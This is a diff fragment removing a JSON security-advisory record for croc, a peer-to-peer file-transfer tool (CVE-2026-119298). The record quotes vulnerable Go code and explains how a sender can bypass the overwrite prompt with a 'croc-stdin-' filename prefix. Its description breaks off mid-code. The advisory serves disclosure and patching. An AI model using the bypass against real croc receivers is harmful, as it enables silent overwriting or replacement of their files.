-      "description": "## Summary\n\ncroc is an end-to-end encrypted peer-to-peer file transfer tool. On the receiving side, the confirmation that normally protects an existing file from being overwritten or resumed is skipped whenever the received file's name starts with `croc-stdin-`, regardless of whether the incoming transfer is actually a text transfer. A sender can therefore name a file `croc-stdin-<existing-name>` and silently overwrite, truncate, or replace an existing file of that name in the receiver's working directory - including removing the existing file and substituting a symlink - without the `Overwrite?` prompt that the standard path requires. The exemption was introduced to keep croc's internal text-transfer artifacts from triggering prompts, but it is keyed on the filename prefix rather than on the transfer type, so any ordinary file transfer can claim the exemption.\n\n## Vulnerability Details\n\nAffected code at commit `b6f27da9401f2c3647c1adb6b77a46bb8c0923d2` (HEAD, v11.5.1+1):\n\nThe receive-side file-readiness loop in `src/croc/croc.go` decides whether to prompt before overwriting or resuming an existing destination file. The decision is made around line 3413:\n\n```go\nisStdinName := strings.HasPrefix(path.Base(fileInfo.Name), \"croc-stdin-\")\n...\nif destinationExists && !c.Options.Overwrite && !c.Options.Rename && !isStdinName {\n    resumable := fileInfo.Size > 0 && fileInfo.Symlink == \"\" && recipientFileInfo.Mode().IsRegular()\n    overwrite, promptErr := askReceiveOverwrite(c.clientContext(), fileInfo, resumable)\n    if promptErr != nil {\n        return promptErr\n    }\n    if !overwrite {\n        continue\n    }\n}\n```\n\n`isStdinName` is derived purely from the received file's basename. The prompt is suppressed for any such name, even when `c.Options.SendingText` is false and the transfer is an ordinary file transfer whose name the sender chose.\n\nWhen the prompt is skipped and the transfer declares `fileInfo.Size == 0` or a symlink (`fileInfo.Symlink != \"\"`), the loop calls `createEmptyFileAndFinish()` (src/croc/croc.go:3245), which - before creating the new entry - removes any existing file at the destination:\n\n```go\nif fileInfo.Symlink != \"\" {\n    if err = validateReceiveSymlinkTarget(fileInfo.FolderRemote, fileInfo.Symlink); err != nil {\n        return\n    }\n    log.Debug(\"creating symlink\")\n    // remove symlink if it exists\n    if _, errExists := root.Lstat(pathToFile); errExists == nil {\n        if err = root.Remove(pathToFile); err != nil {\n            return ",
-      "publishedAt": "2026-11-09T22:40:12Z",
-      "updatedAt": "2026-11-09T22:40:14Z",
-      "url": "https://github.com/advisories/GHSA-x89h-7h96-v88f",
-      "references": [
-        "https://github.com/schollz/croc/security/advisories/GHSA-x89h-7h96-v88f",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-119298",
-        "https://github.com/schollz/croc/pull/1327",
-        "https://github.com/schollz/croc/commit/25fe49b6f14db99f517e902cfef76299ad0a95a3",
-        "https://github.com/schollz/croc/releases/tag/v11.5.2",
-        "https://github.com/advisories/GHSA-x89h-7h96-v88f"
-      ],
-      "patchUrls": [
-        "https://github.com/schollz/croc/pull/1327",
-        "https://github.com/schollz/croc/commit/25fe49b6f14db99f517e902cfef76299ad0a95a3"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/schollz/croc/v11",
-          "lt": "11.5.2",
-          "id": "CVE-2026-119298",
-          "ghsaId": "GHSA-x89h-7h96-v88f",
-          "cve": "CVE-2026-119298",
-          "cwe": "CWE-73",
-          "sev": "medium",
-          "note": "croc: Overwrite-confirmation bypass via a crafted \"croc-stdin-\" filename on receive"
-        },
-        {
-          "ecosystem": "go",
-          "name": "github.com/schollz/croc/v10",
-          "le": "10.7.0",
-          "id": "CVE-2026-119298",
-          "ghsaId": "GHSA-x89h-7h96-v88f",
-          "cve": "CVE-2026-119298",
-          "cwe": "CWE-73",
-          "sev": "medium",
-          "note": "croc: Overwrite-confirmation bypass via a crafted \"croc-stdin-\" filename on receive"
-        },
-        {
-          "ecosystem": "go",
-          "name": "github.com/schollz/croc/v9",
-          "le": "9.6.17",
-          "id": "CVE-2026-119298",
-          "ghsaId": "GHSA-x89h-7h96-v88f",
-          "cve": "CVE-2026-119298",
-          "cwe": "CWE-73",
-          "sev": "medium",
-          "note": "croc: Overwrite-confirmation bypass via a crafted \"croc-stdin-\" filename on receive"
-        },
-        {
-          "ecosystem": "go",
-          "name": "github.com/schollz/croc/v8",
-          "le": "8.6.12",
-          "id": "CVE-2026-119298",
-          "ghsaId": "GHSA-x89h-7h96-v88f",
-          "cve": "CVE-2026-119298",
-          "cwe": "CWE-73",
-          "sev": "medium",
-          "note": "croc: Overwrite-confirmation bypass via a crafted \"croc-stdin-\" filename on receive"
-        },
-        {
-          "ecosystem": "go",
-          "name": "github.com/schollz/croc/v6",
-          "le": "6.4.11",
-          "id": "CVE-2026-119298",
-          "ghsaId": "GHSA-x89h-7h96-v88f",
-          "cve": "CVE-2026-119298",
-          "cwe": "CWE-73",
-          "sev": "medium",
-          "note": "croc: Overwrite-confirmation bypass via a crafted \"croc-stdin-\" filename on receive"
-        },
-        {
-          "ecosystem": "go",
-          "name": "github.com/schollz/croc",
-          "le": "3.0.6",
-          "id": "CVE-2026-119298",
-          "ghsaId": "GHSA-x89h-7h96-v88f",
-          "cve": "CVE-2026-119298",
-          "cwe": "CWE-73",
-          "sev": "medium",
-          "note": "croc: Overwrite-confirmation bypass via a crafted \"croc-stdin-\" filename on receive"
         }
       ],
       "kev": false,
